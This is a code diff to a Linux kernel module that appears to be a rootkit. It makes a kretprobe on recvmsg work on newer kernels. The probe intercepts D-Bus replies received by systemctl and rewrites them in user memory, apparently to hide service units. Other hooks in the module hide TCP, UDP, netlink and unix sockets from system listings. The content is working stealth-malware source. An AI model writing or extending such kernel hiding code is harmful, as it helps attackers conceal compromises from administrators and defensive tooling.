@@ -1261,6 +1261,130 @@ static notrace asmlinkage long hooked_netlink_seq_show(struct seq_file *seq,
     return orig_netlink_seq_show(seq, v);
 }
 
+/* F15: D-Bus filter kretprobe for systemctl list-units on <4.17 targets.
+ *
+ * sys_recvmsg(int fd, struct user_msghdr __user *msg, unsigned flags).
+ * entry_handler saves fd + msghdr pointer; ret_handler navigates the iov,
+ * copies the buffer and applies nch_filter_dbus_msg.
+ *
+ * Runs in kretprobe trampoline context (preempt disabled) — use GFP_ATOMIC.
+ * copy_from_user/copy_to_user are safe on x86: no sleeping, extable handles
+ * faults. sockfd_lookup does only atomic refcount operations here. */
+struct dbus_kret_data {
+    int fd;
+    struct user_msghdr __user *umsg;
+    bool do_filter;
+};
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static struct kretprobe nch_dbus_rp;
+static bool nch_dbus_rp_on;
+#endif
+
+static int dbus_recvmsg_entry(struct kretprobe_instance *ri,
+                               struct pt_regs *regs)
+{
+    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
+    char comm[TASK_COMM_LEN];
+
+    /* Only pay the cost for systemctl processes. */
+    get_task_comm(comm, current);
+    if (strncmp(comm, "systemctl", 9) != 0) {
+        d->do_filter = false;
+        return 0;
+    }
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    /* __x64_sys_recvmsg(const struct pt_regs *regs): the kretprobe entry
+     * regs->di is the syscall pt_regs pointer, not the fd. */
+    {
+        struct pt_regs *sr = (struct pt_regs *)regs->di;
+        if (!sr) {
+            d->do_filter = false;
+            return 0;
+        }
+        d->fd   = (int)sr->di;
+        d->umsg = (struct user_msghdr __user *)sr->si;
+    }
+#else
+    d->fd        = (int)regs->di;
+    d->umsg      = (struct user_msghdr __user *)regs->si;
+#endif
+    d->do_filter = true;
+    return 0;
+}
+
+static int dbus_recvmsg_ret(struct kretprobe_instance *ri,
+                              struct pt_regs *regs)
+{
+    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+    struct socket *sock;
+    int err;
+    struct user_msghdr kmsg;
+    struct iovec iov;
+    unsigned char *kbuf;
+
+    /* Skip if not systemctl, nothing received, or message suspiciously large. */
+    if (!d->do_filter || ret <= 0 || ret > 131072)
+        return 0;
+
+    err = 0;
+    sock = sockfd_lookup(d->fd, &err);
+    if (!sock)
+        return 0;
+
+    /* D-Bus lives on AF_UNIX sockets only. */
+    if (sock->sk->sk_family != AF_UNIX) {
+        sockfd_put(sock);
+        return 0;
+    }
+    sockfd_put(sock);
+
+    /* Navigate msghdr → first iov → data buffer.  kretprobe context has
+     * preemption disabled: disable page faults around every user access. */
+    pagefault_disable();
+    if (!d->umsg || copy_from_user(&kmsg, d->umsg, sizeof(kmsg)) != 0) {
+        pagefault_enable();
+        return 0;
+    }
+    if (kmsg.msg_iovlen < 1 || !kmsg.msg_iov) {
+        pagefault_enable();
+        return 0;
+    }
+    if (copy_from_user(&iov, kmsg.msg_iov, sizeof(iov)) != 0) {
+        pagefault_enable();
+        return 0;
+    }
+    pagefault_enable();
+    if (!iov.iov_base || iov.iov_len == 0)
+        return 0;
+    /* Never read past the first iovec; a multi-iov D-Bus message is left
+     * untouched (fail open) instead of copying ret bytes from iov_base. */
+    if (iov.iov_len < (size_t)ret)
+        return 0;
+
+    kbuf = kmalloc(ret, GFP_ATOMIC);
+    if (!kbuf)
+        return 0;
+
+    pagefault_disable();
+    if (copy_from_user(kbuf, iov.iov_base, ret)) {
+        pagefault_enable();
+        kfree(kbuf);
+        return 0;
+    }
+    pagefault_enable();
+
+    if (nch_filter_dbus_msg(kbuf, ret)) {
+        pagefault_disable();
+        (void)copy_to_user(iov.iov_base, kbuf, ret);
+        pagefault_enable();
+    }
+
+    kfree(kbuf);
+    return 0;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hooked_tcp4_seq_show, &orig_tcp4_seq_show),
@@ -1398,111 +1522,6 @@ static int hook_udp6_seq_show_kp(struct pt_regs *regs)
         (unsigned long)v < PAGE_SIZE)
         return 0;
     return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
-}
-
-/* F15: D-Bus filter kretprobe for systemctl list-units on <4.17 targets.
- *
- * sys_recvmsg(int fd, struct user_msghdr __user *msg, unsigned flags).
- * entry_handler saves fd + msghdr pointer; ret_handler navigates the iov,
- * copies the buffer and applies nch_filter_dbus_msg.
- *
- * Runs in kretprobe trampoline context (preempt disabled) — use GFP_ATOMIC.
- * copy_from_user/copy_to_user are safe on x86: no sleeping, extable handles
- * faults. sockfd_lookup does only atomic refcount operations here. */
-struct dbus_kret_data {
-    int fd;
-    struct user_msghdr __user *umsg;
-    bool do_filter;
-};
-
-static int dbus_recvmsg_entry(struct kretprobe_instance *ri,
-                               struct pt_regs *regs)
-{
-    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
-    char comm[TASK_COMM_LEN];
-
-    /* Only pay the cost for systemctl processes. */
-    get_task_comm(comm, current);
-    if (strncmp(comm, "systemctl", 9) != 0) {
-        d->do_filter = false;
-        return 0;
-    }
-    d->fd        = (int)regs->di;
-    d->umsg      = (struct user_msghdr __user *)regs->si;
-    d->do_filter = true;
-    return 0;
-}
-
-static int dbus_recvmsg_ret(struct kretprobe_instance *ri,
-                              struct pt_regs *regs)
-{
-    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
-    long ret = (long)regs->ax;
-    struct socket *sock;
-    int err;
-    struct user_msghdr kmsg;
-    struct iovec iov;
-    unsigned char *kbuf;
-
-    /* Skip if not systemctl, nothing received, or message suspiciously large. */
-    if (!d->do_filter || ret <= 0 || ret > 131072)
-        return 0;
-
-    err = 0;
-    sock = sockfd_lookup(d->fd, &err);
-    if (!sock)
-        return 0;
-
-    /* D-Bus lives on AF_UNIX sockets only. */
-    if (sock->sk->sk_family != AF_UNIX) {
-        sockfd_put(sock);
-        return 0;
-    }
-    sockfd_put(sock);
-
-    /* Navigate msghdr → first iov → data buffer.  kretprobe context has
-     * preemption disabled: disable page faults around every user access. */
-    pagefault_disable();
-    if (!d->umsg || copy_from_user(&kmsg, d->umsg, sizeof(kmsg)) != 0) {
-        pagefault_enable();
-        return 0;
-    }
-    if (kmsg.msg_iovlen < 1 || !kmsg.msg_iov) {
-        pagefault_enable();
-        return 0;
-    }
-    if (copy_from_user(&iov, kmsg.msg_iov, sizeof(iov)) != 0) {
-        pagefault_enable();
-        return 0;
-    }
-    pagefault_enable();
-    if (!iov.iov_base || iov.iov_len == 0)
-        return 0;
-    /* Never read past the first iovec; a multi-iov D-Bus message is left
-     * untouched (fail open) instead of copying ret bytes from iov_base. */
-    if (iov.iov_len < (size_t)ret)
-        return 0;
-
-    kbuf = kmalloc(ret, GFP_ATOMIC);
-    if (!kbuf)
-        return 0;
-
-    pagefault_disable();
-    if (copy_from_user(kbuf, iov.iov_base, ret)) {
-        pagefault_enable();
-        kfree(kbuf);
-        return 0;
-    }
-    pagefault_enable();
-
-    if (nch_filter_dbus_msg(kbuf, ret)) {
-        pagefault_disable();
-        (void)copy_to_user(iov.iov_base, kbuf, ret);
-        pagefault_enable();
-    }
-
-    kfree(kbuf);
-    return 0;
 }
 
 /* P6 phase 4: unix_seq_show on the kprobe backend. Same shape as the
@@ -1829,11 +1848,35 @@ notrace int hiding_tcp_init(void)
         nch_nl_dump_rp_on = true;
     if (register_kprobe(&nch_nl_uni_kp) == 0)
         nch_nl_uni_on = true;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    /* F15 on the ftrace tier: the ftrace backend has no kretprobe table,
+     * so register the D-Bus recvmsg filter directly. __x64_sys_recvmsg
+     * takes a pt_regs pointer; dbus_recvmsg_entry dereferences it. */
+    {
+        unsigned long a = (unsigned long)resolve_sym("__x64_sys_recvmsg");
+        if (a) {
+            nch_dbus_rp.kp.symbol_name = NULL;
+            nch_dbus_rp.kp.addr = (kprobe_opcode_t *)a;
+            nch_dbus_rp.entry_handler = dbus_recvmsg_entry;
+            nch_dbus_rp.handler = dbus_recvmsg_ret;
+            nch_dbus_rp.data_size = sizeof(struct dbus_kret_data);
+            nch_dbus_rp.maxactive = 256;
+            if (register_kretprobe(&nch_dbus_rp) == 0)
+                nch_dbus_rp_on = true;
+        }
+    }
+#endif
     return 0;
 }
 
 notrace void hiding_tcp_exit(void)
 {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    if (nch_dbus_rp_on) {
+        unregister_kretprobe(&nch_dbus_rp);
+        nch_dbus_rp_on = false;
+    }
+#endif
     if (nch_nl_dump_rp_on) {
         unregister_kretprobe(&nch_nl_dump_rp);
         if (nch_nl_dump_rp.nmissed)
